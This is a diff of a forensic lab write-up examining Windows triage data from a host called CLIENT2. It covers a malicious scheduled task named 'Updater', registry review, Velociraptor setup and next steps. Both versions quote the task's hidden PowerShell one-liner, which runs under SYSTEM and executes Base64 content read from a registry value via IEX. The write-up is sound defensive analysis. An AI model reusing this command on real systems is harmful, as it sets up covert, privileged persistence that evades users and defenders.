@@ -2,83 +2,60 @@
 
 ## Objective
 
-Examine the Windows endpoint evidence from CLIENT2 to identify activity associated with the suspicious download, including file execution, persistence mechanisms and changes to the system.
+I examined the supplied Windows triage data from CLIENT2 to look for signs of execution and persistence linked to the suspicious download.
 
 ## Evidence examined
 
-The supplied `Triage.7z` archive was extracted into a separate working directory. The original archive was kept separately from the extracted analysis copy.
+I extracted `Triage.7z` into my working directory and kept the supplied archive separate. The collection includes the NTFS Master File Table (`$MFT`), machine and user registry hives, Windows Event Logs and scheduled task definitions.
 
-The extracted Windows triage collection contains:
+The event logs include Security, System, PowerShell, Sysmon and Task Scheduler records. These provide several sources to compare when building a picture of activity on the workstation.
 
-- The NTFS Master File Table (`$MFT`)
-- Machine registry hives, including `SYSTEM`, `SOFTWARE`, `SAM` and `SECURITY`
-- User registry hives for Alice and other local profiles
-- Windows Event Logs, including PowerShell, Sysmon, Security and Task Scheduler logs
-- Scheduled task definitions under `Windows/System32/Tasks`
+## Scheduled task: Updater
 
-These artefacts provide sources for examining execution, persistence and host activity.
+I found and examined a scheduled task named `Updater` under `Windows/System32/Tasks`.
 
-## Examination performed
+The task XML identifies `BCS\\alice` as its author. It records a registration time of `2024-08-30T16:01:14` and a logon trigger of `2024-08-30T16:01:00`. The task is configured to run as Local System, using SID `S-1-5-18`.
 
-### Scheduled task review
-
-A scheduled task named `Updater` was located in the extracted Windows task directory and its XML definition was examined.
-
-The task records:
-
-- **Author:** `BCS\alice`
-- **Registration time:** `2024-08-30T16:01:14`
-- **Logon trigger:** `2024-08-30T16:01:00`
-- **Execution context:** Local System, represented by SID `S-1-5-18`
-- **Action:** Launches PowerShell in a hidden, non-interactive session
-
-The task action contains the following command:
+Its action launches PowerShell in a hidden, non interactive session:
 
 ```powershell
-powershell -NonI -W hidden -c "IEX ([Text.Encoding]::UNICODE.GetString([Convert]::FromBase64String((gp HKLM:\Software\Microsoft\Network debug).debug)))"
+powershell -NonI -W hidden -c "IEX ([Text.Encoding]::UNICODE.GetString([Convert]::FromBase64String((gp HKLM:\\Software\\Microsoft\\Network debug).debug)))"
 ```
 
-The command attempts to read the `debug` value from `HKLM\Software\Microsoft\Network`, Base64-decode its contents, interpret the result as Unicode text and execute it using PowerShell's `IEX` expression.
+The command reads a value named `debug` from `HKLM\\Software\\Microsoft\\Network`, decodes it from Base64 and Unicode, then passes the result to PowerShell's `IEX` command for execution.
 
-This is a suspicious execution pattern because the task retrieves executable content from the registry rather than referencing a conventional script file. The task is configured to run as Local System, making the persistence mechanism significant.
+The combination of a hidden PowerShell process, registry stored content and Local System execution makes this task suspicious. It is evidence of a persistence mechanism configured on the endpoint. The command also gives a specific registry location to investigate for the payload.
 
-### Registry examination
+## Registry review
 
-The SOFTWARE hive was examined and the `Microsoft\Network` key was exported for review.
+I examined the SOFTWARE hive and exported the `Microsoft\\Network` key. The export contained a `Media` subkey, but I did not find the `debug` value referenced by the scheduled task.
 
-The examined export contained a `Media` subkey, but the expected `debug` value was not present. The command in the scheduled task therefore identifies a registry location requiring further investigation, but the payload itself has not been recovered from the hive examined so far.
+That means the payload was not recovered from the hive state I examined. It does not prove the value never existed. The registry transaction logs and any other available hive state would need to be checked before ruling out recovery.
 
-The absence of the value in this export does not establish that it never existed. The available hive state, transaction logs and any other relevant registry evidence would need to be assessed before drawing that conclusion.
+I kept a separate working copy of the SOFTWARE hive. Its SHA256 hash matched the extracted source file.
 
-### File system artefacts
+## File system and event log artefacts
 
-The extracted collection includes an `$MFT` file. Its presence was confirmed, but detailed parsing and correlation with the suspicious download have not yet been completed.
+The triage collection includes an `$MFT` file, but I have not parsed it yet. I therefore have not used it to attribute file creation, modification or deletion activity.
 
-The available collection was also checked for USN Journal data. A usable journal stream has not yet been located or validated, so no file creation, rename or deletion sequence is attributed to the journal at this stage.
+The collection also contains Windows event logs that can help validate the task activity and identify related process execution. Those logs still need focused review and correlation with the PCAP and Splunk findings. I have not confirmed a usable USN Journal stream in the material examined so far.
 
-## Velociraptor examination
+## Velociraptor
 
-A remapped Velociraptor client was configured against the extracted Windows triage directory. The client connected to the local Velociraptor server and appeared as a Windows client.
+I configured Velociraptor in the analysis environment and connected a remapped client to the local server. The client appeared in the interface, but its mapped filesystem did not show the expected directory contents.
 
-The mapped filesystem did not expose the expected directory contents in the Velociraptor interface. As a result, successful artifact collection from this remapped client could not be confirmed. The scheduled task and registry findings documented above were examined directly from the extracted evidence, not obtained from a successful Velociraptor hunt.
+I could not confirm a successful artifact collection from this client. The task and registry observations in this write up came from examining the extracted files directly, not from a Velociraptor hunt.
 
-## Current assessment
+## Assessment
 
-The `Updater` scheduled task is a confirmed persistence-related artefact in the supplied triage collection. Its hidden PowerShell action attempts to retrieve and execute content stored in a machine-wide registry value.
+The `Updater` task is the clearest persistence related artefact identified in the endpoint data so far. Its action is designed to retrieve content from a registry value and execute it through PowerShell under the Local System account.
 
-The payload has not been recovered from the SOFTWARE hive export examined. The relationship between this task and the suspicious `update.exe.hta` download also remains to be established through further endpoint artefact analysis and correlation with the network and SIEM findings.
+I have not recovered that content from the SOFTWARE hive export. I also have not yet established the exact relationship between this task and the downloaded `update.exe.hta` file. That needs to be tested against the event logs, filesystem metadata and the network and SIEM evidence.
 
-## Outstanding examination
+## Next steps
 
-- Parse the MFT and search for relevant file paths and timestamps.
-- Continue examining scheduled tasks and startup locations for related persistence.
-- Review relevant PowerShell, Sysmon, Security and Task Scheduler event logs.
-- Determine whether the registry value can be recovered from another hive state or supporting registry data.
-- Locate and validate USN Journal data before using it to reconstruct file activity.
-- Correlate endpoint timestamps and artefacts with the PCAP and SIEM findings.
+The endpoint investigation remains in progress. I still need to parse the MFT, review the relevant PowerShell, Sysmon and Task Scheduler events, check the registry transaction logs and correlate the results with the earlier PCAP and Splunk analysis.
 
-## Limitations and evidence handling
+## Evidence handling
 
-The Velociraptor client connection was successful, but mapped filesystem browsing and artifact collection were not validated. No Velociraptor hunt results are claimed in this report.
-
-Analysis was performed against extracted working copies. The original triage archive was kept separate. Only sanitised investigative notes and supporting material are published; original case evidence is not redistributed in this repository.
+The original triage archive was kept separate from the extracted working data. The `Updater` task file was also copied into a separate analysis directory and its SHA256 hash matched the extracted source. Original case evidence is not included in this repository.
